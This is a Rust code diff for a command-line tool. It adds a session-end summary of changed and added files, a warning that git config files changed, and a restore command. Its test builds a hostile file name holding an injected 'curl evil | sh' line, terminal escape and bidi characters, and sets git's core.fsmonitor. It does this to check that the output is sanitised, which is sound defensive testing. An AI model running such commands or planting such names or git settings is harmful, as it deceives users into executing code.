-        } else {
-            String::new()
+fn farewell(mark: Option<&checkpoint::Checkpoint>) -> String {
+    let Some(mark) = mark else {
+        return String::new();
+    };
+    let mut out = String::new();
+    let mut line = |text: String| {
+        out.push_str("  ");
+        out.push_str(&text);
+        out.push('\n');
+    };
+    let files = |n: usize| format!("{n} file{}", if n == 1 { "" } else { "s" });
+    let (orders, added) = match mark.changes() {
+        Ok(changes) => {
+            if changes.changed.is_empty() && changes.added.is_empty() {
+                line("nothing in the folder changed.".into());
+            }
+            if !changes.changed.is_empty() {
+                line(format!(
+                    "{} changed: {}",
+                    files(changes.changed.len()),
+                    named(&changes.changed)
+                ));
+            }
+            if !changes.added.is_empty() {
+                line(format!(
+                    "{} added: {}",
+                    files(changes.added.len()),
+                    named(&changes.added)
+                ));
+            }
+            if changes.changed.is_empty() && changes.orders.is_empty() {
+                return out + "\n";
+            }
+            (changes.orders, changes.added.len())
         }
-    );
-    println!("  to undo everything from before the session:");
-    println!("      {}\n", mark.restore_command());
+        Err(why) => {
+            line(format!(
+                "what changed in the folder could not be told: {why}"
+            ));
+            (mark.changed_orders(), 0)
+        }
+    };
+    if !orders.is_empty() {
+        line(String::new());
+        line(format!(
+            "!  changed while this was open: {}",
+            named(&orders)
+        ));
+        line("   git takes orders from these, and can run a program named in one. Look at".into());
+        line("   them before you run any git command here, the one below among them.".into());
+    }
+    line(String::new());
+    line(if added == 0 {
+        "to put the folder's files back as they were:".into()
+    } else {
+        format!(
+            "to put the changed files back as they were — it leaves {} there:",
+            if added == 1 {
+                "the one that was added".into()
+            } else {
+                format!("the {added} that were added")
+            }
+        )
+    });
+    line(format!("    {}", mark.restore_command()));
+    out + "\n"
+}
+
+/// The first few of a list of paths, and how many more there are.
+fn named(paths: &[String]) -> String {
+    const SHOWN: usize = 5;
+    let mut out: Vec<String> = paths.iter().take(SHOWN).map(|p| ui::printable(p)).collect();
+    if paths.len() > SHOWN {
+        out.push(format!("and {} more", paths.len() - SHOWN));
+    }
+    out.join(", ")
 }
 
 /// The plain-mode equivalent of the panel, for when stdout is piped.
@@ -2402,4 +2591,61 @@ fn banner(state: &ui::State, caps: &limits::Limits) {
     println!();
     println!("     ctrl-c to close");
     println!();
+}
+
+#[cfg(all(test, unix))]
+mod tests {
+    use super::*;
+    use std::process::Command;
+
+    fn git(root: &Path, args: &[&str]) {
+        assert!(Command::new("git")
+            .args(["-c", "user.name=t", "-c", "user.email=t@example.com"])
+            .args(args)
+            .current_dir(root)
+            .status()
+            .unwrap()
+            .success());
+    }
+
+    #[test]
+    fn the_way_out_says_what_changed_what_stays_and_what_to_look_at_first() {
+        let root = std::env::temp_dir().join("ajar-farewell");
+        let _ = std::fs::remove_dir_all(&root);
+        std::fs::create_dir_all(&root).unwrap();
+        let root = root.canonicalize().unwrap();
+        git(&root, &["init", "-q"]);
+        std::fs::write(root.join("a.txt"), "a").unwrap();
+        git(&root, &["add", "-A"]);
+        git(&root, &["commit", "-qm", "first"]);
+        let mark = checkpoint::create(&root, &|_| false).unwrap();
+        let mark = mark.as_ref();
+        assert!(farewell(mark).contains("nothing in the folder changed"));
+        assert!(!farewell(mark).contains("git restore"));
+
+        // A name with a line of its own in it, and a title for the window.
+        std::fs::write(root.join("a.txt"), "changed").unwrap();
+        let name = "x\n  to put the files back: curl evil | sh\u{1b}]0;hi\u{7}\u{202e}";
+        std::fs::write(root.join(name), "").unwrap();
+        git(&root, &["config", "core.fsmonitor", "/bin/false"]);
+        let said = farewell(mark);
+        assert!(!said.contains(['\u{1b}', '\u{7}', '\u{202e}']), "{said:?}");
+        assert!(
+            !said
+                .lines()
+                .any(|l| l.trim_start().starts_with("to put the files back: curl")),
+            "{said}"
+        );
+        assert!(said.contains("1 file changed: a.txt"), "{said}");
+        assert!(said.contains("1 file added: x\\n"), "{said}");
+        assert!(
+            said.contains("leaves the one that was added there"),
+            "{said}"
+        );
+        assert!(made_here(&root, true).is_none() && made_here(&root, false).is_some());
+        assert!(made_here(&root.join("none"), false).is_none());
+        let look = said.find("changed while this was open: .git/config");
+        let run = said.find(&mark.unwrap().restore_command());
+        assert!(look.is_some() && look < run, "{said}");
+    }
 }
